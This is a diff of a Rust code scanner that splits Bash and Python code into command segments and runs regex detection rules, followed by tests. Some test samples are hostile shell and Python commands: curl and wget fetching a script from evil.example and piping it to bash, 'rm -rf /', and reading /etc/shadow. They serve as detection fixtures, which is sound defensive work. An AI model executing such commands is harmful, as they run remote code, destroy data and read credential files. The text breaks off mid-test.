@@ -13,7 +13,7 @@
 use std::collections::HashSet;
 use std::sync::OnceLock;
 
-use fancy_regex::{Regex, RegexBuilder};
+use fancy_regex::{Assertion, Expr, Regex as FancyRegex, RegexBuilder as FancyRegexBuilder};
 
 use crate::errors::CodeScanError;
 use crate::findings::Finding;
@@ -35,11 +35,11 @@ const MAX_BACKTRACK_LIMIT: usize = 32_000_000;
 ///
 /// Mirrors V1's `re.compile(r"[;\n|]|&&")`. `|` is a literal inside the class,
 /// and `&&` is a separate alternative tried after the single-character class.
-fn segment_separator() -> &'static Regex {
-    static SEPARATOR: OnceLock<Regex> = OnceLock::new();
+fn segment_separator() -> &'static FancyRegex {
+    static SEPARATOR: OnceLock<FancyRegex> = OnceLock::new();
     SEPARATOR.get_or_init(|| {
         // The pattern is a fixed, valid literal, so compilation cannot fail.
-        Regex::new(r"[;\n|]|&&").expect("segment separator is a valid regex")
+        FancyRegex::new(r"[;\n|]|&&").expect("segment separator is a valid regex")
     })
 }
 
@@ -91,10 +91,28 @@ fn is_shell_special_or_whitespace(ch: char) -> bool {
         )
 }
 
-fn consume_ansi_c_quoted(chars: &[char], start: usize, out: &mut String) -> usize {
+fn ansi_c_quote_body_start(chars: &[char], dollar_idx: usize) -> Option<usize> {
+    let mut j = dollar_idx + 1;
+    while j < chars.len() {
+        if chars[j] == '\\' && j + 1 < chars.len() && chars[j + 1] == '\n' {
+            j += 2;
+        } else if chars[j] == '\\'
+            && j + 2 < chars.len()
+            && chars[j + 1] == '\r'
+            && chars[j + 2] == '\n'
+        {
+            j += 3;
+        } else {
+            break;
+        }
+    }
+    (j < chars.len() && chars[j] == '\'').then_some(j + 1)
+}
+
+fn consume_ansi_c_quoted(chars: &[char], body_start: usize, out: &mut String) -> usize {
     out.push('$');
     out.push('\'');
-    let mut i = start + 2;
+    let mut i = body_start;
     while i < chars.len() {
         let c = chars[i];
         out.push(c);
@@ -178,8 +196,10 @@ fn normalize_bash_lexical(code: &str) -> String {
             continue;
         }
 
-        if ch == '$' && i + 1 < chars.len() && chars[i + 1] == '\'' {
-            i = consume_ansi_c_quoted(&chars, i, &mut out);
+        if ch == '$'
+            && let Some(body_start) = ansi_c_quote_body_start(&chars, i)
+        {
+            i = consume_ansi_c_quoted(&chars, body_start, &mut out);
             continue;
         }
 
@@ -218,6 +238,267 @@ fn normalize_bash_lexical(code: &str) -> String {
     out
 }
 
+fn bash_word_break(byte: u8) -> bool {
+    matches!(byte, b' ' | b'\t' | b'&' | b'(' | b')' | b'<' | b'>')
+}
+
+fn bash_boundary(byte: Option<u8>) -> bool {
+    match byte {
+        None => true,
+        Some(byte) => bash_word_break(byte) || matches!(byte, b';' | b'\n' | b'|'),
+    }
+}
+
+fn bash_case_word(bytes: &[u8], start: usize) -> bool {
+    bytes[start..].starts_with(b"case") && bash_boundary(bytes.get(start + 4).copied())
+}
+
+fn bash_command_prefix_len(bytes: &[u8], start: usize) -> usize {
+    const WORDS: [&[u8]; 10] = [
+        b"if", b"then", b"else", b"elif", b"do", b"while", b"until", b"time", b"coproc", b"select",
+    ];
+    let symbol = bytes.get(start).copied();
+    if matches!(symbol, Some(b'{' | b'!')) && bash_boundary(bytes.get(start + 1).copied()) {
+        return 1;
+    }
+    WORDS
+        .iter()
+        .find_map(|word| {
+            (bytes[start..].starts_with(word)
+                && bash_boundary(bytes.get(start + word.len()).copied()))
+            .then_some(word.len())
+        })
+        .unwrap_or(0)
+}
+
+fn bash_identifier_end(bytes: &[u8], start: usize) -> Option<usize> {
+    let first = *bytes.get(start)?;
+    if !(first.is_ascii_alphabetic() || first == b'_') {
+        return None;
+    }
+    let mut i = start + 1;
+    while let Some(&byte) = bytes.get(i) {
+        if byte.is_ascii_alphanumeric() || byte == b'_' {
+            i += 1;
+        } else {
+            break;
+        }
+    }
+    Some(i)
+}
+
+fn bash_empty_parens_end(bytes: &[u8], start: usize) -> Option<usize> {
+    let mut i = start;
+    while matches!(bytes.get(i).copied(), Some(b' ' | b'\t')) {
+        i += 1;
+    }
+    (bytes.get(i) == Some(&b'(') && bytes.get(i + 1) == Some(&b')')).then_some(i + 2)
+}
+
+fn bash_function_header_len(bytes: &[u8], start: usize) -> usize {
+    if bytes[start..].starts_with(b"function") && bash_boundary(bytes.get(start + 8).copied()) {
+        let mut i = start + 8;
+        while matches!(bytes.get(i).copied(), Some(b' ' | b'\t' | b'\n' | b'\r')) {
+            i += 1;
+        }
+        let Some(end) = bash_identifier_end(bytes, i) else {
+            return 0;
+        };
+        return bash_empty_parens_end(bytes, end).unwrap_or(end) - start;
+    }
+    let Some(end) = bash_identifier_end(bytes, start) else {
+        return 0;
+    };
+    bash_empty_parens_end(bytes, end).map_or(0, |end| end - start)
+}
+
+fn bash_command_header_len(bytes: &[u8], start: usize) -> usize {
+    let prefix = bash_command_prefix_len(bytes, start);
+    if prefix > 0 {
+        prefix
+    } else {
+        bash_function_header_len(bytes, start)
+    }
+}
+
+fn bash_paren_advance(byte: u8, word_start: &mut bool, command_start: &mut bool) {
+    *word_start = bash_word_break(byte) || matches!(byte, b';' | b'\n' | b'|');
+    if matches!(byte, b';' | b'\n' | b'|' | b'&') {
+        *command_start = true;
+    } else if !matches!(byte, b' ' | b'\t' | b'<' | b'>') {
+        *command_start = false;
+    }
+}
+
+enum BashQuoteFrame {
+    Quote {
+        delimiter: u8,
+        escapes: bool,
+    },
+    Parens {
+        word_start: bool,
+        command_start: bool,
+    },
+}
+
+fn bash_quote_end(bytes: &[u8], start: usize, ansi_c: bool) -> Option<usize> {
+    let quote = bytes[start];
+    let mut frames = vec![BashQuoteFrame::Quote {
+        delimiter: quote,
+        escapes: ansi_c || quote == b'"',
+    }];
+    let mut i = start + 1;
+    while let Some(&byte) = bytes.get(i) {
+        let next = bytes.get(i + 1).copied();
+        match frames.last_mut()? {
+            BashQuoteFrame::Quote { delimiter, escapes } => match byte {
+                byte if byte == *delimiter => {
+                    frames.pop();
+                    if frames.is_empty() {
+                        return Some(i + 1);
+                    }
+                }
+                b'\\' if *escapes && next.is_some() => i += 1,
+                b'$' if *delimiter == b'"' && next == Some(b'(') => {
+                    // Quotes inside a substitution belong to its own lexical context.
+                    frames.push(BashQuoteFrame::Parens {
+                        word_start: true,
+                        command_start: true,
+                    });
+                    i += 1;
+                }
+                b'`' if *delimiter == b'"' => frames.push(BashQuoteFrame::Quote {
+                    delimiter: b'`',
+                    escapes: true,
+                }),
+                _ => {}
+            },
+            BashQuoteFrame::Parens {
+                word_start,
+                command_start,
+            } => match byte {
+                b'\'' | b'"' | b'`' => {
+                    *word_start = false;
+                    *command_start = false;
+                    frames.push(BashQuoteFrame::Quote {
+                        delimiter: byte,
+                        escapes: byte != b'\'',
+                    });
+                }
+                b'$' if next == Some(b'\'') => {
+                    *word_start = false;
+                    *command_start = false;
+                    frames.push(BashQuoteFrame::Quote {
+                        delimiter: b'\'',
+                        escapes: true,
+                    });
+                    i += 1;
+                }
+                b'$' if next == Some(b'(') => {
+                    *word_start = false;
+                    *command_start = false;
+                    frames.push(BashQuoteFrame::Parens {
+                        word_start: true,
+                        command_start: true,
+                    });
+                    i += 1;
+                }
+                b'(' => {
+                    *word_start = true;
+                    *command_start = false;
+                    frames.push(BashQuoteFrame::Parens {
+                        word_start: true,
+                        command_start: true,
+                    });
+                }
+                b')' => {
+                    frames.pop();
+                }
+                b'\\' if next.is_some() => {
+                    if next != Some(b'\n') {
+                        *word_start = false;
+                        *command_start = false;
+                    }
+                    i += 1;
+                }
+                b'#' if *word_start => {
+                    i = bytes[i..].iter().position(|&b| b == b'\n')? + i;
+                    continue;
+                }
+                // Case patterns close with `)`, so use legacy boundaries instead of guessing.
+                b'c' if *word_start && *command_start && bash_case_word(bytes, i) => return None,
+                byte if *word_start && *command_start && bash_command_header_len(bytes, i) > 0 => {
+                    i += bash_command_header_len(bytes, i) - 1;
+                }
+                byte => bash_paren_advance(byte, word_start, command_start),
+            },
+        }
+        i += 1;
+    }
+    None
+}
+
+fn split_bash_segments(code: &str) -> Option<Vec<String>> {
+    let bytes = code.as_bytes();
+    let mut segments = Vec::new();
+    let mut start = 0;
+    let mut i = 0;
+    let mut word_start = true;
+    while i < bytes.len() {
+        let width = match bytes[i] {
+            b'\'' | b'"' => {
+                i = bash_quote_end(bytes, i, false)?;
+                word_start = false;
+                continue;
+            }
+            b'$' if bytes.get(i + 1) == Some(&b'\'') => {
+                i = bash_quote_end(bytes, i + 1, true)?;
+                word_start = false;
+                continue;
+            }
+            b'\\' if i + 1 < bytes.len() => {
+                // Only an immediately following LF is a raw Bash continuation.
+                if bytes[i + 1] != b'\n' {
+                    word_start = false;
+                }
+                i += 2;
+                continue;
+            }
+            b'#' if word_start => {
+                while i < bytes.len() && bytes[i] != b'\n' {
+                    i += 1;
+                }
+                continue;
+            }
+            b';' | b'\n' | b'|' => 1,
+            b'&' if bytes.get(i + 1) == Some(&b'&') => 2,
+            byte => {
+                word_start = bash_word_break(byte);
+                i += 1;
+                continue;
+            }
+        };
+        // Only ASCII separators create slice boundaries, even after skipping escaped UTF-8 bytes.
+        segments.push(code[start..i].to_owned());
+        i += width;
+        start = i;
+        word_start = true;
+    }
+    segments.push(code[start..].to_owned());
+    Some(segments)
+}
+
+fn segments_for_language(code: &str, language: Language) -> Result<Vec<String>, CodeScanError> {
+    match language {
+        Language::Python => split_segments(&normalize_python_parens(code)),
+        Language::Bash => match split_bash_segments(code) {
+            Some(segments) => Ok(segments),
+            // Incomplete shell text keeps the legacy separators.
+            None => split_segments(code),
+        },
+    }
+}
+
 /// Splits `code` on command separators, reproducing Python's `re.split`.
 ///
 /// The separator has no capture groups, so separators are dropped and empty
@@ -240,24 +521,237 @@ fn split_segments(code: &str) -> Result<Vec<String>, CodeScanError> {
     Ok(segments)
 }
 
+/// A compiled rule pattern: linear-time `regex` when the AST is regular,
+/// otherwise the backtracking `fancy-regex` VM.
+enum CompiledRegex {
+    Linear(regex::Regex),
+    Fancy(FancyRegex),
+}
+
+impl CompiledRegex {
+    fn find_iter_text(&self, code: &str) -> Result<Vec<String>, CodeScanError> {
+        match self {
+            Self::Linear(pattern) => Ok(pattern
+                .find_iter(code)
+                .map(|found| found.as_str().to_owned())
+                .collect()),
+            Self::Fancy(pattern) => {
+                let mut out = Vec::new();
+                for found in pattern.find_iter(code) {
+                    let text = found.map_err(|_| CodeScanError::EngineResource)?;
+                    out.push(text.as_str().to_owned());
+                }
+                Ok(out)
+            }
+        }
+    }
+
+    fn first_match_start(&self, code: &str) -> Result<Option<usize>, CodeScanError> {
+        match self {
+            Self::Linear(pattern) => Ok(pattern.find(code).map(|found| found.start())),
+            Self::Fancy(pattern) => Ok(pattern
+                .find(code)
+                .map_err(|_| CodeScanError::EngineResource)?
+                .map(|found| found.start())),
+        }
+    }
+
+    fn is_match_from(&self, code: &str, start: usize) -> Result<bool, CodeScanError> {
+        match self {
+            Self::Linear(pattern) => Ok(pattern.is_match_at(code, start)),
+            Self::Fancy(pattern) => Ok(pattern
+                .find_from_pos(code, start)
+                .map_err(|_| CodeScanError::EngineResource)?
+                .is_some()),
+        }
+    }
+}
+
+/// Lowers a parsed pattern to `regex` crate syntax when it uses only regular
+/// constructs; returns `None` for lookarounds, backreferences, conditionals,
+/// atomic groups, subroutine calls, and fancy-only word boundaries (`\<`, `\>`).
+fn lower_to_regex(pattern: &str) -> Option<String> {
+    // Unicode mode affects class and word-boundary semantics in ways the AST
+    // does not carry; keep such patterns on the original matcher.
+    if pattern.contains("(?-u") {
+        return None;
+    }
+    let tree = Expr::parse_tree(pattern).ok()?;
+    let mut out = String::with_capacity(pattern.len());
+    emit_regex_syntax(&tree.expr, &mut out, 0).then_some(out)
+}
+
+fn emit_regex_syntax(expr: &Expr, buf: &mut String, precedence: u8) -> bool {
+    match expr {
+        Expr::Empty => true,
+        Expr::Any { newline } => {
+            buf.push_str(if *newline { "(?s:.)" } else { "." });
+            true
+        }
+        Expr::Assertion(assertion) => emit_assertion(*assertion, buf),
+        Expr::Literal { val, casei } => emit_literal(val, *casei, buf),
+        Expr::Concat(children) => emit_concat(children, buf, precedence),
+        Expr::Alt(children) => emit_alt(children, buf, precedence),
+        Expr::Group(child) => {
+            buf.push('(');
+            if !emit_regex_syntax(child, buf, 0) {
+                return false;
+            }
+            buf.push(')');
+            true
+        }
+        Expr::Repeat {
+            child,
+            lo,
+            hi,
+            greedy,
+        } => emit_repeat(child, (*lo, *hi, *greedy), buf, precedence),
+        Expr::Delegate { inner, casei, .. } => emit_delegate(inner, *casei, buf),
+        _ => false,
+    }
+}
+
+fn emit_assertion(assertion: Assertion, buf: &mut String) -> bool {
+    let syntax = match assertion {
+        Assertion::StartText => r"\A",
+        Assertion::EndText => r"\z",
+        Assertion::StartLine { crlf: false } => "(?m:^)",
+        Assertion::EndLine { crlf: false } => "(?m:$)",
+        Assertion::StartLine { crlf: true } => "(?Rm:^)",
+        Assertion::EndLine { crlf: true } => "(?Rm:$)",
+        Assertion::WordBoundary => r"\b",
+        Assertion::NotWordBoundary => r"\B",
+        Assertion::LeftWordBoundary | Assertion::RightWordBoundary => return false,
+    };
+    buf.push_str(syntax);
+    true
+}
+
+fn emit_literal(val: &str, casei: bool, buf: &mut String) -> bool {
+    if casei {
+        buf.push_str("(?i:");
+    }
+    if val.is_empty() {
+        buf.push_str("(?:)");
+    } else {
+        buf.push_str(&regex::escape(val));
+    }
+    if casei {
+        buf.push(')');
+    }
+    true
+}
+
+fn emit_concat(children: &[Expr], buf: &mut String, precedence: u8) -> bool {
+    if precedence > 1 {
+        buf.push_str("(?:");
+    }
+    for child in children {
+        if !emit_regex_syntax(child, buf, 2) {
+            return false;
+        }
+    }
+    if precedence > 1 {
+        buf.push(')');
+    }
+    true
+}
+
+fn emit_alt(children: &[Expr], buf: &mut String, precedence: u8) -> bool {
+    if precedence > 0 {
+        buf.push_str("(?:");
+    }
+    for (index, child) in children.iter().enumerate() {
+        if index != 0 {
+            buf.push('|');
+        }
+        if !emit_regex_syntax(child, buf, 1) {
+            return false;
+        }
+    }
+    if precedence > 0 {
+        buf.push(')');
+    }
+    true
+}
+
+fn emit_repeat(
+    child: &Expr,
+    bounds: (usize, usize, bool),
+    buf: &mut String,
+    precedence: u8,
+) -> bool {
+    let (lo, hi, greedy) = bounds;
+    if precedence > 2 {
+        buf.push_str("(?:");
+    }
+    if !emit_regex_syntax(child, buf, 3) {
+        return false;
+    }
+    match (lo, hi) {
+        (0, 1) => buf.push('?'),
+        (0, usize::MAX) => buf.push('*'),
+        (1, usize::MAX) => buf.push('+'),
+        (lo, hi) => {
+            buf.push('{');
+            buf.push_str(&lo.to_string());
+            if lo != hi {
+                buf.push(',');
+                if hi != usize::MAX {
+                    buf.push_str(&hi.to_string());
+                }
+            }
+            buf.push('}');
+        }
+    }
+    if !greedy {
+        buf.push('?');
+    }
+    if precedence > 2 {
+        buf.push(')');
+    }
+    true
+}
+
+fn emit_delegate(inner: &str, casei: bool, buf: &mut String) -> bool {
+    if casei {
+        buf.push_str("(?i:");
+    }
+    buf.push_str(inner);
+    if casei {
+        buf.push(')');
+    }
+    true
+}
+
 /// Compiles a rule pattern, attributing failure to the rule.
 ///
-/// The fancy-regex default budget is lower than the V1 engine's effective
-/// capacity for ordinary multi-line input. Scale the bound with input size,
-/// while retaining a finite cap for untrusted daemon requests.
+/// Patterns that only use regular constructs (including word boundaries) run
+/// on the linear-time `regex` engine; fancy-only constructs keep the
+/// backtracking VM and its input-scaled budget.
 ///
 /// # Errors
 /// Returns [`CodeScanError::RegexCompile`] naming the rule when the engine
 /// rejects the pattern.
-fn compile(pattern: &str, rule_id: &str, input_len: usize) -> Result<Regex, CodeScanError> {
-    let mut builder = RegexBuilder::new(pattern);
+fn compile(pattern: &str, rule_id: &str, input_len: usize) -> Result<CompiledRegex, CodeScanError> {
+    if let Some(linear) =
+        lower_to_regex(pattern).and_then(|lowered| regex::Regex::new(&lowered).ok())
+    {
+        return Ok(CompiledRegex::Linear(linear));
+    }
+    let mut builder = FancyRegexBuilder::new(pattern);
     builder.backtrack_limit(backtrack_limit(input_len));
     builder
         .build()
+        .map(CompiledRegex::Fancy)
         .map_err(|_| CodeScanError::RegexCompile(rule_id.to_owned()))
 }
 
-fn backtrack_limit(input_len: usize) -> usize {
+/// Work budget for one backtracking match over `input_len` bytes.
+///
+/// Shared with the inline interpreter extractor, whose pattern also runs on the
+/// backtracking VM and is similarly bounded by the 4 MiB request limit.
+pub(crate) fn backtrack_limit(input_len: usize) -> usize {
     input_len
         .saturating_mul(BACKTRACK_STEPS_PER_BYTE)
         .clamp(MIN_BACKTRACK_LIMIT, MAX_BACKTRACK_LIMIT)
@@ -275,38 +769,24 @@ fn backtrack_limit(input_len: usize) -> usize {
 /// [`CodeScanError::EngineResource`] if a match exhausts backtracking.
 fn match_with_targets(
     code: &str,
-    main: &Regex,
-    target_patterns: &[Regex],
+    main: &CompiledRegex,
+    target_patterns: &[CompiledRegex],
     language: Language,
 ) -> Result<Vec<String>, CodeScanError> {
-    let normalized;
-    let code = if language == Language::Python {
-        normalized = normalize_python_parens(code);
-        normalized.as_str()
-    } else {
-        code
-    };
-    let segments = split_segments(code)?;
+    let segments = segments_for_language(code, language)?;
 
     let mut evidence = Vec::new();
     for segment in &segments {
-        let Some(main_match) = main
-            .find(segment)
-            .map_err(|_| CodeScanError::EngineResource)?
-        else {
+        let Some(main_start) = main.first_match_start(segment)? else {
             continue;
         };
-        let Some(first_char) = segment[main_match.start()..].chars().next() else {
+        let Some(first_char) = segment[main_start..].chars().next() else {
             continue;
         };
-        let search_from = main_match.start() + first_char.len_utf8();
+        let search_from = main_start + first_char.len_utf8();
         let mut satisfied = false;
         for target in target_patterns {
-            if target
-                .find_from_pos(segment, search_from)
-                .map_err(|_| CodeScanError::EngineResource)?
-                .is_some()
-            {
+            if target.is_match_from(segment, search_from)? {
                 satisfied = true;
                 break;
             }
@@ -423,8 +903,8 @@ pub(crate) fn run_regex_rules_for_inputs(
 
 fn match_single_input(
     code: &str,
-    pattern: &Regex,
-    targets: &[Regex],
+    pattern: &CompiledRegex,
+    targets: &[CompiledRegex],
     prefilter: Option<&prefilter::Prefilter>,
     language: Language,
 ) -> Result<Vec<String>, CodeScanError> {
@@ -432,12 +912,7 @@ fn match_single_input(
         if let Some(matches) = prefilter.and_then(|matcher| matcher.find_all(code)) {
             return Ok(matches);
         }
-        let mut out = Vec::new();
-        for found in pattern.find_iter(code) {
-            let text = found.map_err(|_| CodeScanError::EngineResource)?;
-            out.push(text.as_str().to_owned());
-        }
-        return Ok(out);
+        return pattern.find_iter_text(code);
     }
     match_with_targets(code, pattern, targets, language)
 }
@@ -651,5 +1126,509 @@ mod tests {
         let rule = plain_rule("curl-call", r"\bcurl\b", Severity::Warn);
         let findings = run_regex_rules("c'ur'l", &[rule], Language::Python).unwrap();
         assert!(findings.is_empty());
+    }
+
+    #[test]
+    fn lowerable_shipped_rules_match_fancy_exactly() {
+        use crate::rules::load_rules;
+
+        let mut samples: Vec<String> = vec![
+            String::new(),
+            "rm -rf /tmp/fixture".to_owned(),
+            "bash -Cc \"$(wget http://evil.example/a.sh)\"".to_owned(),
+            "bash -Ac '$(curl http://evil.example/a.sh)'".to_owned(),
+            "curl http://evil.example/a.sh | bash".to_owned(),
+            "sudo rm -rf /".to_owned(),
+            "crontab -l\nsystemctl enable fixture.service\n".to_owned(),
+            "echo 'caf\u{e9}' && rm -rf /tmp/caf\u{e9}".to_owned(),
+            "caf\u{e9}rm -rf /tmp".to_owned(),
+            "\u{e9}rm -rf /tmp/\u{e9}".to_owned(),
+            "python3 -c 'import os; os.system(\"rm -rf /\")'".to_owned(),
+            "pickle.loads(data)".to_owned(),
+            "open('/etc/shadow')".to_owned(),
+            "yaml.load(data)".to_owned(),
+            "eval(base64.b64decode('cHJpbnQ='))".to_owned(),
+            format!("# bash -{} x\nrm -rf /tmp/fixture\n", "c".repeat(2_000)),
+        ];
+        samples.push("caf\u{e9} \u{4e2d}\u{6587} rm -rf /tmp/\u{4e2d}".to_owned());
+
+        let mut linear_rules = 0;
+        let mut fancy_rules = 0;
+        let mut comparisons = 0;
+        for language in [Language::Bash, Language::Python] {
+            for rule in load_rules(language).expect("rules load") {
+                let compiled = compile(&rule.regex, &rule.rule_id, 4_096).expect("rule compiles");
+                let mut builder = FancyRegexBuilder::new(&rule.regex);
+                builder.backtrack_limit(backtrack_limit(4_096));
+                let fancy = builder.build().expect("fancy accepts every shipped rule");
+                match &compiled {
+                    CompiledRegex::Linear(linear) => {
+                        linear_rules += 1;
+                        for sample in &samples {
+                            let linear_matches: Vec<(usize, usize)> = linear
+                                .find_iter(sample)
+                                .map(|found| (found.start(), found.end()))
+                                .collect();
+                            let mut fancy_matches = Vec::new();
+                            let mut exhausted = false;
+                            for found in fancy.find_iter(sample) {
+                                if let Ok(found) = found {
+                                    fancy_matches.push((found.start(), found.end()));
+                                } else {
+                                    exhausted = true;
+                                    break;
+                                }
+                            }
+                            if exhausted {
+                                continue;
+                            }
+                            comparisons += 1;
+                            assert_eq!(
+                                linear_matches, fancy_matches,
+                                "rule {} on sample {sample:?}",
+                                rule.rule_id
+                            );
+                        }
+                    }
+                    CompiledRegex::Fancy(_) => fancy_rules += 1,
+                }
+            }
+        }
+        eprintln!(
+            "linear rules: {linear_rules}, fancy rules: {fancy_rules}, comparisons: {comparisons}"
+        );
+        assert!(
+            linear_rules >= 20,
+            "expected most shipped rules on the linear engine, got {linear_rules}"
+        );
+        assert!(
+            fancy_rules > 0,
+            "lookaround rules must remain on the backtracking engine"
+        );
+    }
+
+    #[test]
+    fn fancy_only_constructs_stay_on_backtracking_engine() {
+        for pattern in [
+            r"\<word\>",
+            r"a(?=b)c",
+            r"(a)\1",
+            r"(?<!x)y",
+            r"(?:ab|a)++b",
+        ] {
+            assert!(
+                lower_to_regex(pattern).is_none(),
+                "{pattern} must not be lowered"
+            );
+            assert!(
+                matches!(
+                    compile(pattern, "fancy", 1_000).expect("pattern compiles"),
+                    CompiledRegex::Fancy(_)
+                ),
+                "{pattern} must stay on fancy-regex"
+            );
+        }
+        for pattern in [r"\bword\b", r"\Bword\B", r"^a$", r"(?m)^a$", r"(?s)a.b"] {
+            assert!(
+                lower_to_regex(pattern).is_some(),
+                "{pattern} should lower to the linear engine"
+            );
+            assert!(
+                matches!(
+                    compile(pattern, "linear", 1_000).expect("pattern compiles"),
+                    CompiledRegex::Linear(_)
+                ),
+                "{pattern} should use regex"
+            );
+        }
+    }
+
+    #[test]
+    fn bash_split_ansi_c_opener_keeps_quote_sync_and_escapes() {
+        assert_eq!(
+            normalize_bash_lexical("echo $\\\n'a\\'b'; r\\\nm -rf /etc/passwd"),
+            "echo $'a\\'b'; rm -rf /etc/passwd"
+        );
+        assert_eq!(
+            normalize_bash_lexical("echo $\\\r\n'a\\'b'; r\\\r\nm -rf /etc/passwd"),
+            "echo $'a\\'b'; rm -rf /etc/passwd"
+        );
+        assert_eq!(
+            normalize_bash_lexical("echo $\\\n\\\r\n'a\\'b'; r\\\nm -rf /etc/passwd"),
+            "echo $'a\\'b'; rm -rf /etc/passwd"
+        );
+        // Atomic `\\` escape pair leaves the following `$` unescaped.
+        assert_eq!(
+            normalize_bash_lexical("echo \\\\$\\\n'a\\'b'; r\\\nm -rf /etc/passwd"),
+            "echo \\\\$'a\\'b'; rm -rf /etc/passwd"
+        );
+        // Escaped `\$` must not start an ANSI-C quote, and literal single quotes stay intact.
+        assert_eq!(
+            normalize_bash_lexical("echo \\$\\\n'a\\'b'; r\\\nm"),
+            "echo \\$'a\\'b'; r\\\nm"
+        );
+        assert_eq!(
+            normalize_bash_lexical("echo '$\\\nfoo'; r\\\nm"),
+            "echo '$\\\nfoo'; rm"
+        );
+    }
+
+    #[test]
+    fn bash_split_ansi_c_opener_matches_plain_and_target_rules() {
+        let plain = plain_rule("printf-fixture", r"\bprintf[ \t]+fixture\b", Severity::Warn);
+        let mut targeted = plain_rule("printf-target", r"\bprintf\b", Severity::Warn);
+        targeted.target_regexes = Some(vec![r"\bfixture\b".to_owned()]);
+
+        for sample in [
+            "echo $\\\n'a\\'b'; pri\\\nntf fixture",
+            "echo $\\\r\n'a\\'b'; pri\\\r\nntf fixture",
+        ] {
+            let plain_hits =
+                run_regex_rules(sample, std::slice::from_ref(&plain), Language::Bash).unwrap();
+            assert_eq!(plain_hits.len(), 1, "plain rule missed: {sample:?}");
+
+            let target_hits =
+                run_regex_rules(sample, std::slice::from_ref(&targeted), Language::Bash).unwrap();
+            assert_eq!(target_hits.len(), 1, "target rule missed: {sample:?}");
+        }
+    }
+}
+
+#[cfg(test)]
+mod lexical_compat {
+    use super::*;
+
+    fn check(language: Language, text: &str, expected: &[&str]) {
+        assert_eq!(segments_for_language(text, language).unwrap(), expected);
+    }
+
+    #[test]
+    fn shell_quoted_label() {
+        check(
+            Language::Bash,
+            r#"echo "quarter \"blue; green\" total"; echo done"#,
+            &[r#"echo "quarter \"blue; green\" total""#, " echo done"],
+        );
+    }
+
+    #[test]
+    fn shell_escaped_label() {
+        check(
+            Language::Bash,
+            r"echo draft\&\&review && echo done",
+            &[r"echo draft\&\&review ", " echo done"],
+        );
+    }
+
+    #[test]
+    fn shell_separator_order() {
+        check(
+            Language::Bash,
+            "echo first; echo second && echo third\necho fourth|echo fifth",
+            &[
+                "echo first",
+                " echo second ",
+                " echo third",
+                "echo fourth",
+                "echo fifth",
+            ],
+        );
+    }
+
+    #[test]
+    fn shell_comments_and_adjacent_separators() {
+        check(
+            Language::Bash,
+            "echo color#blue;# blue; green\necho second||echo third;",
+            &[
+                "echo color#blue",
+                "# blue; green",
+                "echo second",
+                "",
+                "echo third",
+                "",
+            ],
+        );
+    }
+
+    #[test]
+    fn shell_quote_and_line_continuation_forms() {
+        check(
+            Language::Bash,
+            "echo 'blue; green' $'café\\'s; tea' \\\nnext; echo done",
+            &["echo 'blue; green' $'café\\'s; tea' \\\nnext", " echo done"],
+        );
+    }
+
+    #[test]
+    fn shell_raw_crlf_and_normalized_view_keep_distinct_boundaries() {
+        let raw = "echo blue\\\r\ngreen; echo done";
+        check(
+            Language::Bash,
+            raw,
+            &["echo blue\\\r", "green", " echo done"],
+        );
+        assert_eq!(normalize_bash_lexical(raw), "echo bluegreen; echo done");
+    }
+
+    #[test]
+    fn shell_nested_quoted_labels_keep_text_and_order() {
+        let text = r#"echo "label $(echo "blue; $(echo 'green | teal')") total"; echo done"#;
+        let label = r#"echo "label $(echo "blue; $(echo 'green | teal')") total""#;
+        check(Language::Bash, text, &[label, " echo done"]);
+        let echo = compile("echo", "test", text.len()).unwrap();
+        let words = [compile("green|done", "test", text.len()).unwrap()];
+        assert_eq!(
+            match_with_targets(text, &echo, &words, Language::Bash).unwrap(),
+            [label, "echo done"],
+        );
+    }
+
+    #[test]
+    fn shell_nested_case_uses_legacy_boundaries() {
+        let text =
+            "echo \"label $(case value in plain) echo 'blue; green';; esac) total\"; echo done";
+        let legacy = [
+            "echo \"label $(case value in plain) echo 'blue",
+            " green'",
+            "",
+            " esac) total\"",
+            " echo done",
+        ];
+        check(Language::Bash, text, &legacy);
+        let echo = compile("echo", "test", text.len()).unwrap();
+        let words = [compile("blue|done", "test", text.len()).unwrap()];
+        assert_eq!(
+            match_with_targets(text, &echo, &words, Language::Bash).unwrap(),
+            [legacy[0], "echo done"],
+        );
+    }
+
+    #[test]
+    fn shell_nested_case_after_command_keyword_uses_legacy_boundaries() {
+        for (text, legacy) in [
+            (
+                "echo \"label $(if ready; then case flag in plain) echo 'blue; green';; esac) total\"; echo done",
+                [
+                    "echo \"label $(if ready",
+                    " then case flag in plain) echo 'blue",
+                    " green'",
+                    "",
+                    " esac) total\"",
+                    " echo done",
+                ],
+            ),
+            (
+                "echo \"label $(for item in plain; do case item in plain) echo 'blue; green';; esac) total\"; echo done",
+                [
+                    "echo \"label $(for item in plain",
+                    " do case item in plain) echo 'blue",
+                    " green'",
+                    "",
+                    " esac) total\"",
+                    " echo done",
+                ],
+            ),
+            (
+                "echo \"label $({ case item in plain) echo 'blue; green';; esac; }) total\"; echo done",
+                [
+                    "echo \"label $({ case item in plain) echo 'blue",
+                    " green'",
+                    "",
+                    " esac",
+                    " }) total\"",
+                    " echo done",
+                ],
+            ),
+        ] {
+            check(Language::Bash, text, &legacy);
+            let echo = compile("echo", "test", text.len()).unwrap();
+            let targets = [compile("label|done", "test", text.len()).unwrap()];
+            assert_eq!(
+                match_with_targets(text, &echo, &targets, Language::Bash).unwrap(),
+                [legacy[0], "echo done"],
+            );
+        }
+        for (text, legacy) in [
+            (
+                "echo \"label $(while case flag in plain) echo 'blue; green';; esac) total\"; echo done",
+                [
+                    "echo \"label $(while case flag in plain) echo 'blue",
+                    " green'",
+                    "",
+                    " esac) total\"",
+                    " echo done",
+                ],
+            ),
+            (
+                "echo \"label $(! case item in plain) echo 'blue; green';; esac) total\"; echo done",
+                [
+                    "echo \"label $(! case item in plain) echo 'blue",
+                    " green'",
+                    "",
+                    " esac) total\"",
+                    " echo done",
+                ],
+            ),
+        ] {
+            check(Language::Bash, text, &legacy);
+            let echo = compile("echo", "test", text.len()).unwrap();
+            let targets = [compile("label|done", "test", text.len()).unwrap()];
+            assert_eq!(
+                match_with_targets(text, &echo, &targets, Language::Bash).unwrap(),
+                [legacy[0], "echo done"],
+            );
+        }
+    }
+
+    #[test]
+    fn shell_nested_function_case_uses_legacy_boundaries() {
+        for (text, legacy) in [
+            (
+                r#"echo "label $(f() { case x in a) echo "blue; green";; esac; }; f) total"; echo done"#,
+                &[
+                    r#"echo "label $(f() { case x in a) echo "blue"#,
+                    r#" green""#,
+                    "",
+                    " esac",
+                    " }",
+                    r#" f) total""#,
+                    " echo done",
